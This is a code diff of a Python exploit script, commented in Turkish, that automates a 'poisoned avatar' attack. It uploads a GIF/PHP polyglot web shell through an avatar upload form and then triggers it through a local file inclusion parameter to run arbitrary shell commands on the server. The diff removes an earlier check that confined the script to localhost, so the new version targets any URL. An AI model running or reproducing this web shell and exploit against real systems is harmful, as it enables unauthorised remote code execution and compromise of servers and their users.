@@ -1,129 +1,111 @@
 #!/usr/bin/env python3
-
-import argparse
-import html
-import re
-import sys
-from pathlib import Path
-from urllib.parse import urlparse
-import io
-
 import requests
+import re
+import argparse
+
+def exploit_lfi_rce(target_base_url: str, command: str, skip_upload: bool = False) -> str:
+    target_base_url = target_base_url.rstrip('/')
+    
+    print(f"[1] Hedef: {target_base_url}")
+    print(f"[1] Komut: {command}")
+    
+    uploaded_filename = "uploads/avatar.gif"
+    
+    if not skip_upload:
+        # --- ADIM 1: Payload Oluşturma ve Yükleme ---
+        print("[2] Polyglot payload oluşturulup yükleniyor...")
+        payload_content = 'GIF89a<?php system($_GET["cmd"]); ?>'
+        
+        files = {
+            'avatar': ('avatar.gif', payload_content, 'image/gif')
+        }
+        
+        upload_url = f"{target_base_url}/upload.php"
+        try:
+            r_upload = requests.post(upload_url, files=files, timeout=10)
+            if r_upload.status_code == 200:
+                print(f"[+] Upload HTTP: {r_upload.status_code}")
+                # Yanıtta dosya adını yakala
+                match = re.search(r'uploads/([a-zA-Z0-9_\-\.]+\.gif)', r_upload.text)
+                if match:
+                    uploaded_filename = f"uploads/{match.group(1)}"
+                    print(f"[+] Yüklenen Dosya: {uploaded_filename}")
+            else:
+                print(f"[-] Upload Başarısız: HTTP {r_upload.status_code}")
+                return ""
+        except requests.exceptions.RequestException as e:
+            print(f"[-] Upload Bağlantı Hatası: {e}")
+            return ""
+    else:
+        print("[2] Upload adımı atlandı.")
+
+    # --- ADIM 2: LFI/RCE Tetikleme ---
+    print("[3] LFI/RCE tetikleniyor...")
+    lfi_url = f"{target_base_url}/index.php"
+    params = {
+        "page": uploaded_filename,
+        "cmd": command
+    }
+    
+    try:
+        r_lfi = requests.get(lfi_url, params=params, timeout=15)
+        if r_lfi.status_code != 200:
+            print(f"[-] LFI Hatası: HTTP {r_lfi.status_code}")
+            return ""
+        
+        print(f"[+] LFI HTTP: {r_lfi.status_code}")
+        
+        # --- ADIM 3: Çıktı Yakalama ve Temizleme ---
+        # 1. <style>, <script> ve <title> bloklarını tamamen sil
+        clean_text = re.sub(r'<style[^>]*>.*?</style>', '', r_lfi.text, flags=re.DOTALL)
+        clean_text = re.sub(r'<script[^>]*>.*?</script>', '', clean_text, flags=re.DOTALL)
+        clean_text = re.sub(r'<title[^>]*>.*?</title>', '', clean_text, flags=re.DOTALL)
+        
+        # 2. HTML taglarını kaldır
+        clean_text = re.sub(r'<[^>]+>', '', clean_text)
+        
+        # 3. GIF89a prefix'ini temizle
+        clean_text = re.sub(r'GIF89a', '', clean_text)
+        
+        # 4. Form içeriğini filtrele (bilinen string'leri kaldır)
+        clean_text = clean_text.replace("Kullanıcı Profil Avatarı Yükle", "")
+        clean_text = clean_text.replace("Hesabınız için hareketli bir profil resmi belirleyin. Güvenlik gereği yalnızca .GIF formatı kabul edilmektedir.", "")
+        clean_text = clean_text.replace("GIF Yükle", "")
+        
+        # 5. Boşlukları temizle
+        clean_text = re.sub(r'\s+', ' ', clean_text).strip()
+        
+        # 6. Sonucu döndür
+        if clean_text:
+            print(f"[+] Komut Çıktısı:\n{'-'*40}\n{clean_text}\n{'-'*40}")
+            return clean_text
+        else:
+            print("[-] Komut çıktısı bulunamadı.")
+            print(f"[-] Ham Yanıt (ilk 500 karakter):\n{r_lfi.text[:500]}")
+            return ""
+            
+    except requests.exceptions.RequestException as e:
+        print(f"[-] LFI Bağlantı Hatası: {e}")
+        return ""
 
 def main():
-    # 1. Argüman Desteği
-    parser = argparse.ArgumentParser(description="LFI/RCE Laboratuvar Otomasyon Betiği")
-    parser.add_argument("--target", required=True, help="Hedef URL (örn: http://127.0.0.1/zehirli)")
-    parser.add_argument("--cmd", default="whoami", help="Çalıştırılacak sistem komutu")
+    parser = argparse.ArgumentParser(description='Zehirli Avatar LFI/RCE Otomasyon Betiği')
+    parser.add_argument('--target', required=True, help='Hedef URL')
+    parser.add_argument('--cmd', default='whoami', help='Çalıştırılacak shell komutu')
+    parser.add_argument('--skip-upload', action='store_true', help='Upload adımını atla (dosya zaten sunucudaysa)')
     args = parser.parse_args()
-
-    target = args.target.rstrip("/")
-    parsed = urlparse(target)
-
-    # 2. Güvenlik / Kapsam Kontrolü
-    if parsed.scheme != "http" or parsed.hostname not in ("127.0.0.1", "localhost"):
-        sys.exit("Hata: Yalnızca yerel laboratuvar (127.0.0.1/localhost) kullanılabilir.")
-
-    if not parsed.path and parsed.path != "/":
-        # Kök dizindeysek veya alt dizindeyse path'ı koru, ama temel URL'yi temizle
-        base_url = f"{parsed.scheme}://{parsed.netloc}{parsed.path}"
-    else:
-        base_url = target
-
-    print(f"[1] Hedef: {base_url}")
-    print(f"[1] Komut: {args.cmd}")
-
-    # 3. Otomatik Payload Üretimi (Bellekten)
-    # GIF89a magic byte'ları ve PHP kodu içeren polyglot payload
-    php_code = '<?php system($_GET["cmd"]); ?>'
-    # GIF başlığı ve dolgu (padding) ekleyerek geçerli bir GIF görünümü ver
-    gif_header = b"GIF89a"
-    # PHP kodunu bytes'a çevir ve gerekirse null byte ile temizle
-    payload_bytes = php_code.encode('utf-8')
     
-    # Basit bir poliglot yapısı: Header + PHP Code + Trailing GIF data
-    # Birçok LFI bağlamında bu yeterli olur
-    full_payload = gif_header + payload_bytes + b"\x00" * 16 # 16 null byte padding
-
-    # 4. Otomatik Yükleme (POST)
-    print("[2] Polyglot payload oluşturuldu ve yükleniyor...")
-    
-    session = requests.Session()
-    session.trust_env = False # Proxy env değişkenlerini yok say
-    
-    # Dosya içeriğini io.BytesIO olarak sarmala
-    payload_file = io.BytesIO(full_payload)
-    payload_file.name = "avatar.gif"
-
-    try:
-        response = session.post(
-            base_url + "/upload.php",
-            files={
-                "avatar": (
-                    "avatar.gif",
-                    payload_file,
-                    "image/gif"
-                )
-            },
-            timeout=15
-        )
-    except requests.RequestException as e:
-        sys.exit(f"Bağlantı hatası (Upload): {e}")
-
-    print(f"[+] Upload HTTP: {response.status_code}")
-
-    if not response.ok:
-        sys.exit("Dosya yükleme başarısız oldu.")
-
-    # Yanıttan dosya yolunu regex ile çek
-    # Örnek yanıt: "Başarıyla yüklendi: uploads/avatar_abc123.gif"
-    match = re.search(r"Başarıyla yüklendi:\s*(uploads/[^\s<\"']+)", response.text)
-    
-    if not match:
-        sys.exit("Dosya yolu alınamadı. Ham yanıt:\n" + response.text[:500])
-
-    uploaded_path = match.group(1)
-    print(f"[+] Yüklenen Dosya Yolu: {uploaded_path}")
-
-    # 5. Otomatik Tetikleme ve Çıktı Ayrıştırma (GET)
-    # LFI/RCE tetikleme
-    print("[3] LFI/RCE tetikleniyor...")
-    
-    # page parametresine göreli yol verildiğinde sunucunun bunu nasıl çözdüğüne göre
-    # genellikle uploads/... yeterli olur. Eğer sunucu kökten referans veriyorsa
-    # bu yoldan devam edilir.
-    trigger_url = f"{base_url}/index.php"
-    params = {
-        "page": uploaded_path,
-        "cmd": args.cmd
-    }
-
-    try:
-        result = session.get(trigger_url, params=params, timeout=15)
-    except requests.RequestException as e:
-        sys.exit(f"Bağlantı hatası (Trigger): {e}")
-
-    print(f"[+] LFI HTTP: {result.status_code}")
-
-    # <pre> bloğunu bul ve temizle
-    matches = re.findall(r"<pre[^>]*>(.*?)</pre>", result.text, re.IGNORECASE | re.DOTALL)
-    
-    if matches:
-        # Son <pre> bloğu genellikle en alakalı çıktıdır
-        output = html.unescape(matches[-1]).strip()
+    if not args.target.startswith(('http://', 'https://')):
+        args.target = f"http://{args.target}"
         
-        if output:
-            print("\n[+] KOMUT ÇIKTISI:")
-            print("-" * 40)
-            print(output)
-            print("-" * 40)
-            print("\n[+] Laboratuvar kontrolü tamamlandı.")
-            return
-
-    # Hata durumu
-    print("[-] Komut çıktısı <pre> bloğunda bulunamadı.")
-    print("[-] Ham yanıt (ilk 500 karakter):")
-    print(result.text[:500])
+    print(f"[*] Zehirli Avatar LFI/RCE Otomasyonu Başlatılıyor...")
+    print("="*50)
+    result = exploit_lfi_rce(args.target, args.cmd, args.skip_upload)
+    if result:
+        print(f"[*] İşlem Başarılı.")
+    else:
+        print(f"[*] İşlem Tamamlandı ancak çıktı yakalanamadı.")
+    print("="*50)
 
 if __name__ == "__main__":
     main()
